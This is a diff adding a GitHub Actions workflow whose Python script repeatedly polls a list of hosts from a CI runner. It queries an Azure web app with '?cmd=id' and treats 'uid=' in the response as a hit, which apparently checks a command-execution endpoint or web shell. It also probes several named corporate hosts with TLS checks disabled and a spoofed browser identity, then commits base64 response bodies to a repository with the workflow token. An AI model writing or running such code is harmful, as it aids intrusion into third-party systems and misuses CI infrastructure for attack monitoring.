@@ -1,0 +1,170 @@
+name: vantage
+on:
+  workflow_dispatch:
+permissions:
+  contents: write
+concurrency:
+  group: vantage
+  cancel-in-progress: false
+jobs:
+  vantage:
+    runs-on: ubuntu-latest
+    timeout-minutes: 300
+    steps:
+      - name: multi-vantage-sentinel
+        continue-on-error: true
+        env:
+          GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          python3 - <<'PY'
+          import os, json, base64, time, datetime, socket, ssl, hashlib
+          import urllib.request, urllib.error, urllib.parse
+
+          REPO = "s-plat-pipfoo-bronga/hello-world"
+          BR = "master"
+          OUT = "i158587"
+          TOK = os.environ.get("GH_TOKEN") or os.environ.get("E2E_GH") or ""
+          RID = os.environ.get("GITHUB_RUN_ID", "manual")
+          if not TOK:
+              print("no gh token in env")
+              raise SystemExit(2)
+
+          UA = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"}
+          HOSTS = [
+              ("m389egress-root", "https://m389egress1796881.azurewebsites.net/"),
+              ("m389egress-cmdid", "https://m389egress1796881.azurewebsites.net/?cmd=id"),
+              ("dpcbom-sso", "https://dpcbomautomation.gapinc.com/api/sso-login"),
+              ("gloss-root", "https://gloss.gapinc.com/"),
+              ("plmprod-root", "https://plmprod.gapinc.com/"),
+              ("plmstagefastdownload", "https://plmstagefastdownload.gapinc.com/"),
+          ]
+
+          def utc(ts=None):
+              return datetime.datetime.fromtimestamp(ts or time.time(), datetime.timezone.utc).strftime("%Y-%m-%dT%H:%M:%SZ")
+
+          def gh(url, method="GET", data=None, timeout=40):
+              h = {"Authorization": "token " + TOK, "User-Agent": "vantage"}
+              if data is not None:
+                  h["Content-Type"] = "application/json"
+              r = urllib.request.Request(url, data=data, method=method, headers=h)
+              try:
+                  with urllib.request.urlopen(r, timeout=timeout) as x:
+                      return x.status, x.read().decode("utf-8", "replace")
+              except urllib.error.HTTPError as e:
+                  try: b = e.read().decode("utf-8", "replace")
+                  except Exception: b = ""
+                  return e.code, b
+              except Exception as e:
+                  return 0, str(e)
+
+          def get_text(path):
+              st, body = gh("https://api.github.com/repos/%s/contents/%s?ref=%s" % (
+                  REPO, urllib.parse.quote(path), BR))
+              if st == 200:
+                  try: return base64.b64decode(json.loads(body)["content"]).decode("utf-8", "replace"), json.loads(body)["sha"]
+                  except Exception: return None, None
+              return None, None
+
+          def put_text(path, text, msg, sha=None):
+              payload = {"message": msg, "content": base64.b64encode(text.encode()).decode(), "branch": BR}
+              if sha: payload["sha"] = sha
+              st, body = gh("https://api.github.com/repos/%s/contents/%s" % (REPO, urllib.parse.quote(path)),
+                            "PUT", json.dumps(payload).encode())
+              return st in (200, 201), st, body[:200]
+
+          def append(path, text, msg, cap=400000):
+              for i in range(4):
+                  old, sha = get_text(path)
+                  merged = (old or "") + text
+                  if len(merged) > 1200000:
+                      merged = merged[-cap:]
+                  ok, st, body = put_text(path, merged, msg, sha)
+                  if ok: return True
+                  time.sleep(2 + i * 2)
+              print("append fail", path, st, body)
+              return False
+
+          def put_json(path, obj, msg):
+              txt = json.dumps(obj, ensure_ascii=False, indent=1)
+              ok, st, body = put_text(path, txt, msg, None)
+              if not ok:
+                  time.sleep(2)
+                  ok, st, body = put_text(path, txt, msg, None)
+              return ok
+
+          def ip_of(host):
+              try:
+                  ips = sorted({a[4][0] for a in socket.getaddrinfo(host, 443, socket.AF_INET)})
+                  return ",".join(ips[:3])
+              except Exception as e:
+                  return "?" + type(e).__name__
+
+          ctx = ssl.create_default_context()
+          ctx.check_hostname = False
+          ctx.verify_mode = ssl.CERT_NONE
+
+          def fetch(url):
+              req = urllib.request.Request(url, headers=UA)
+              try:
+                  r = urllib.request.urlopen(req, timeout=8, context=ctx)
+                  b = r.read(400000)
+                  return r.status, b, dict(r.headers), ""
+              except urllib.error.HTTPError as e:
+                  try: b = e.read(200000)
+                  except Exception: b = b""
+                  return e.code, b, dict(e.headers or {}), ""
+              except Exception as e:
+                  return 0, b"", {}, type(e).__name__ + ":" + str(e)[:120]
+
+          start = time.time()
+          deadline = start + 285 * 60
+          try:
+              eip = urllib.request.urlopen("https://api.ipify.org", timeout=10).read().decode().strip()
+          except Exception:
+              eip = "?"
+
+          base, _ = get_text(OUT + "/BASELINE.json")
+          baseline = {}
+          if base:
+              try: baseline = json.loads(base)
+              except Exception: baseline = {}
+
+          append(OUT + "/VANTAGE.log",
+                 "=== START run=%s egress=%s at=%s baseline=%d\n" % (RID, eip, utc(), len(baseline)),
+                 "VANTAGE start " + RID)
+
+          rnd = 0
+          while time.time() < deadline:
+              rnd += 1
+              lines = []
+              hit_blocks = []
+              for name, url in HOSTS:
+                  host = urllib.parse.urlsplit(url).hostname
+                  ip = ip_of(host)
+                  st, body, hdrs, err = fetch(url)
+                  bl = body.decode("utf-8", "replace")
+                  sha = hashlib.sha256(body).hexdigest()[:12]
+                  prev = baseline.get(name)
+                  hit = ("uid=" in bl) or ("<p>" in bl and st == 200)
+                  changed = prev is not None and (prev.get("status") != st or prev.get("sha") != sha)
+                  lines.append("%s %s ip=%s status=%s len=%d sha=%s err=%s" % (
+                      name, utc(), ip, st, len(body), sha, err))
+                  if hit or (changed and st == 200 and len(body) > 100):
+                      hit_blocks.append("=== HIT %s round=%d %s changed=%s url=%s status=%s ip=%s b64=%s" % (
+                          name, rnd, utc(), changed, url, st, ip, base64.b64encode(body[:120000]).decode()))
+                  if prev is None:
+                      baseline[name] = {"status": st, "len": len(body), "sha": sha, "ip": ip, "first": utc()}
+              append(OUT + "/VANTAGE.log", "\n".join(lines) + "\n" + ("\n".join(hit_blocks) + "\n" if hit_blocks else ""),
+                     "VANTAGE round %d run=%s" % (rnd, RID))
+              put_json(OUT + "/BASELINE.json", baseline, "VANTAGE baseline round %d" % rnd)
+              append(OUT + "/STATUS.txt",
+                     "state=RUNNING run=%s round=%d egress=%s hits=%d at=%s || %s\n" % (
+                         RID, rnd, eip, len(hit_blocks), utc(), " ; ".join(lines)),
+                     "VANTAGE status round %d" % rnd)
+              time.sleep(480)
+              if rnd >= 34:
+                  break
+
+          append(OUT + "/STATUS.txt", "state=FINISHED run=%s rounds=%d at=%s\n" % (RID, rnd, utc()),
+                 "VANTAGE finished " + RID)
+          PY
